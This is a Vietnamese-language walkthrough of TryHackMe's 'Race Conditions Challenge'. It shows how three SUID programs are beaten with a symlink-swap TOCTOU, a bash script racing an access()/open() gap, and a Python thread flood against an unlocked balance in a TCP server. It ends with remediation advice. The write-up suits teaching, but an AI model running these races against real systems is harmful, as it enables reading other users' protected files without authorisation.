@@ -1,0 +1,193 @@
+---
+title: 'Race Conditions Challenge'
+description: 'Ba chương trình SUID mỗi cái thua một cuộc đua: một trình đọc flag kiểm tra symlink trước khi mở file, một bản cat khóa open() dựa trên một kiểm tra access() có khoảng trống usleep(), và một banking server đa luồng có số dư toàn cục không đồng bộ có thể bị đua vượt qua ngưỡng mua.'
+date: 2026-04-05
+platform: tryhackme
+room: 'Race Conditions Challenge'
+roomUrl: 'https://tryhackme.com/room/raceconditions'
+difficulty: medium
+tags:
+  - 'linux'
+  - 'privesc'
+  - 'reverse-engineering'
+vulnClasses:
+  - 'time-of-check to time-of-use'
+  - 'race condition'
+translation: done
+draft: false
+---
+
+## **Race Conditions Challenge — Ba Chương Trình SUID Thua Cuộc Đua**
+
+_Một walkthrough của phòng "Race Conditions Challenge" trên TryHackMe. Đăng nhập với tư cách_ _`race`_ _quyền thấp, ta gặp ba binary SUID — mỗi user một cái — mỗi cái đọc một flag được bảo vệ "một cách an toàn." Cả ba đều hỏng theo cùng một cách: chúng kiểm tra một điều kiện ở một thời điểm rồi hành động dựa trên nó ở một thời điểm khác, chừa lại một khe thời gian để thay đổi thế giới ở giữa. Ta thắng một TOCTOU hoán đổi file, một race access()/open() chặt hơn, và một data race trên số dư ngân hàng không đồng bộ._
+
+> Race Conditions Challenge là phòng huấn luyện được cấp phép trên TryHackMe; mọi thao tác ở đây đều thực hiện trên một mục tiêu luyện tập hợp pháp. Giá trị flag đã được che và hiển thị dưới dạng `THM{<redacted>}`.
+
+---
+
+### **TL;DR**
+
+<Callout type="tldr">
+
+SSH vào với tư cách `race`; mỗi user `walk`, `run`, và `sprint` sở hữu một binary SUID đọc flag của chính nó → **Flag 1** (`walk/anti_flag_reader`): nó kiểm tra đường dẫn có chữ `flag` và file có phải **symlink** không, rồi chờ nhấn Enter trước khi mở — nên chạy nó trên một file thường, hoán đổi file đó thành một symlink trỏ tới `../walk/flag` ở một phiên khác, rồi nhấn Enter (**TOCTOU**) → **Flag 2** (`run/cat2`): nó khóa `open()` dựa trên một kiểm tra `access()` theo sau là `usleep(500)` — một script bash chạy nó ở nền và relink file tới `/home/run/flag` trong khe sleep → **Flag 3** (`sprint/bankingsystem`): một dịch vụ TCP đa luồng giữ một số dư toàn cục **không đồng bộ** (tối đa 10000 mỗi kết nối, flag giá 15000) — dội vào nó bằng các lần deposit đồng thời để một data race đẩy số dư vượt 15000 trong khi một luồng `purchase flag` đọc nó → ba flag.
+
+Kiểm-tra-rồi-dùng với một khe hở ở giữa là toàn bộ phòng này — khe hở đó là nơi kẻ tấn công sống.
+
+</Callout>
+
+### **Mục tiêu**
+
+```bash
+export IP=<target-ip>
+```
+
+Ta đã có quyền SSH với tư cách `race`. Mỗi thư mục home khác chứa một binary SUID, mã nguồn C của nó, và một flag chỉ user đó đọc được:
+
+```text
+race@ip-10-x-x-x:/home$ ls
+race  run  sprint  walk  ...
+# walk/anti_flag_reader   (-rwsr-sr-x walk)
+# run/cat2                (-rwsr-sr-x run)
+# sprint/bankingsystem    (-rwsr-sr-x sprint)
+```
+
+Mỗi chương trình tuyên bố đọc file "một cách an toàn" — và mã nguồn của từng cái nằm ngay đó để đọc.
+
+### **Lỗ hổng — time-of-check to time-of-use**
+
+<Callout type="insight">
+
+Cả ba binary đều ra quyết định dựa trên trạng thái của một thứ gì đó (một file, một số dư) ở một khoảnh khắc, tạm dừng, rồi hành động dựa trên quyết định đó ở một khoảnh khắc sau — giả định rằng không có gì thay đổi ở giữa. Giả định đó chính là lỗi **TOCTOU**: kẻ tấn công dùng khoảng dừng để thay đổi file (hoán nó thành symlink) hoặc giá trị dùng chung (đua nó với các luồng khác). Một lần kiểm tra chỉ đúng với khoảnh khắc nó được chụp; hành động dựa trên một kiểm tra đã cũ là hành động dựa trên một lời nói dối.
+
+</Callout>
+
+### **Bước 1 — Flag 1: hoán file thành symlink sau khi kiểm tra**
+
+`walk/anti_flag_reader` từ chối đường dẫn chứa `flag` và từ chối symlink — nhưng nó lưu các kết quả đó, chờ **Enter**, và chỉ sau đó mới mở file:
+
+```c
+int path_check = strstr(argv[1], "flag");
+lstat(argv[1], &lstat_buf);
+int symlink_check = (S_ISLNK(lstat_buf.st_mode));
+puts("<Press Enter to continue>");
+getchar();                         // <-- the window
+if (path_check || symlink_check) { /* refuse */ }
+else { int fd = open(argv[1], 0); /* print file */ }
+```
+
+Chạy nó trên một file thường ta sở hữu và **đừng nhấn Enter**:
+
+```bash
+race@ip-10-x-x-x:~$ echo hello > test
+race@ip-10-x-x-x:~$ ../walk/anti_flag_reader test
+# Checking ... <Press Enter to continue>      (left waiting)
+```
+
+Trong một phiên SSH thứ hai, thay `test` bằng một symlink trỏ tới flag của walk, rồi quay lại phiên đầu và nhấn Enter:
+
+```bash
+race@ip-10-x-x-x:~$ ln -sf ../walk/flag test
+```
+
+Các kiểm tra đã qua đối với file thường cũ; giờ `open()` đi theo symlink và in ra flag của walk:
+
+```text
+This file can't possibly be the flag. I'll print it out for you:
+THM{<redacted>}
+```
+
+(Làm điều này trong home của `race`, không phải `/tmp` — `fs.protected_symlinks` chặn vụ hoán đổi trong các thư mục ghi được cho mọi người.)
+
+### **Bước 2 — Flag 2: đua khe hở** **`access()`** **/** **`open()`**
+
+`run/cat2` gọi `access()` để kiểm tra quyền của user _thật_, ngủ, rồi `open()` — mẫu không an toàn kinh điển:
+
+```c
+//Time of Check
+context = check_security_contex(argv[1]);   // access(file, R_OK); usleep(500);
+//Time of Use
+if (context == 0) { fd = open(argv[1], 0); /* print file */ }
+```
+
+`usleep(500)` chính là khe hở. Một script ngắn tạo một file đọc được, khởi chạy `cat2` ở nền, và relink đường dẫn tới flag của run trong lúc ngủ:
+
+```bash
+#!/bin/bash
+touch test
+/home/run/cat2 test &        # access() sees our readable file...
+ln -sf /home/run/flag test   # ...then we swap it before open()
+wait
+```
+
+Khi `open()` chạy, đường dẫn trỏ tới flag của run và `cat2` in nó ra:
+
+```text
+The user has access, outputting file...
+THM{<redacted>}
+```
+
+### **Bước 3 — Flag 3: một data race trên số dư không đồng bộ**
+
+`sprint/bankingsystem` là một TCP server đa luồng ở cổng 1337. Một biến toàn cục `money` **duy nhất** không có khóa; `deposit` cộng 10000, và `purchase flag` gửi flag chỉ khi `money >= 15000`. Một kết nối cộng được tối đa 10000 — dưới ngưỡng — nhưng nhiều luồng đồng thời đọc và ghi cùng một biến toàn cục xen kẽ nhau, nên số dư có thể nhảy lên 20000 hoặc 30000:
+
+```c
+int money;                              // shared, no mutex
+...
+if (strstr(buffer, "deposit")) { money += 10000; }
+else if (strstr(buffer, "purchase flag")) {
+    if (money >= 15000) { sendfile(sock, open("/home/sprint/flag", O_RDONLY), 0, 128); money -= 15000; }
+}
+```
+
+Bắn nhiều kết nối `deposit` đồng thời cùng với `purchase flag` và để cuộc đua đẩy số dư vượt 15000 cho một trong các luồng mua:
+
+```python
+import socket, threading
+IP, PORT = "$IP", 1337
+def send(cmd):
+    s = socket.socket(); s.connect((IP, PORT)); s.sendall(cmd.encode())
+    print(s.recv(1024).decode()); s.close()
+for _ in range(1000):
+    threading.Thread(target=send, args=("deposit",)).start()
+    threading.Thread(target=send, args=("purchase flag",)).start()
+```
+
+Đâu đó trong trận dội, một luồng `purchase flag` quan sát thấy một số dư mà các deposit đồng thời đã thổi phồng vượt 15000, và server trao flag:
+
+```text
+Current balance: 20000
+THM{<redacted>}
+```
+
+Ba binary, ba cuộc đua: một lần hoán file, một khe sleep, và một bộ đếm dùng chung không được bảo vệ.
+
+### **Tác động**
+
+<Callout type="critical">
+
+**Trung bình–Cao — CVSS 3.1 7.0** (`AV:L/AC:H/PR:L/UI:N/S:U/C:H/I:H/A:N`). Mỗi chương trình SUID làm lộ một file được bảo vệ của user khác, và dịch vụ ngân hàng cho phép bất kỳ client nào mua một tài nguyên nó không đủ tiền trả:
+
+- **TOCTOU symlink** — file được kiểm tra không phải file được mở, nên một trình đọc SUID bị lừa đọc một mục tiêu tùy ý.
+- **Race** **`access()`\*\***/\***\*`open()`** — kiểm tra quyền và thao tác mở nằm ở hai khoảnh khắc khác nhau, nên một lần relink đúng lúc đọc được một file mà user không được phép.
+- **Trạng thái dùng chung không đồng bộ** — các luồng đồng thời sửa một số dư toàn cục mà không khóa, đánh bại kiểm tra mua.
+
+</Callout>
+
+### **Khuyến nghị khắc phục**
+
+<Callout type="fix">
+
+1. **Kiểm tra và dùng cùng một handle.** `open()` trước, rồi xác thực _file descriptor_ bằng `fstat`/`O_NOFOLLOW`; đừng bao giờ `lstat`-rồi-`open` một đường dẫn mà kẻ tấn công có thể hoán, và đừng tạm dừng giữa kiểm tra và sử dụng.
+2. **Đừng bao giờ khóa** **`open()`** **bằng** **`access()`\*\***.\*\* `access()` kiểm tra real uid và vốn dĩ có tính race với các chương trình SUID; hạ đặc quyền (`seteuid`) và để `open()` thực thi quyền, hoặc dùng `openat2` với `RESOLVE_NO_SYMLINKS`.
+3. **Đồng bộ trạng thái dùng chung.** Bảo vệ số dư bằng một mutex (hoặc atomics) xuyên suốt read-check-write, để các request đồng thời không thể xen kẽ vượt qua ngưỡng.
+
+</Callout>
+
+### **Điểm rút ra**
+
+- **Một lần kiểm tra là một bức ảnh chụp.** Khoảnh khắc bạn hành động dựa trên nó về sau, kẻ tấn công có thể đã thay đổi thứ bạn đã kiểm tra — khe hở đó _chính là_ lỗ hổng.
+- **Symlink biến "file nào" thành đầu vào của kẻ tấn công.** Một trình đọc SUID đi theo một đường dẫn bạn kiểm soát sẽ đọc bất cứ thứ gì bạn trỏ tới.
+- **`access()`** **trước** **`open()`** **là một race kinh điển.** Đó là anti-pattern TOCTOU điển hình chính vì hai lời gọi không thể nguyên tử.
+- **Luồng mà không khóa thì chia sẻ cả lỗi.** Một biến toàn cục không đồng bộ là một cuộc đua đang chờ đủ độ đồng thời; ở đây cuộc đua đó mua được một flag bạn không đủ tiền trả.
+
+Cảm ơn bạn đã đọc. Race Conditions Challenge là ba minh họa gọn gàng cho cùng một ý tưởng — kiểm-tra-rồi-dùng với một khe hở — và ba cách khác nhau để leo vào khe hở đó.
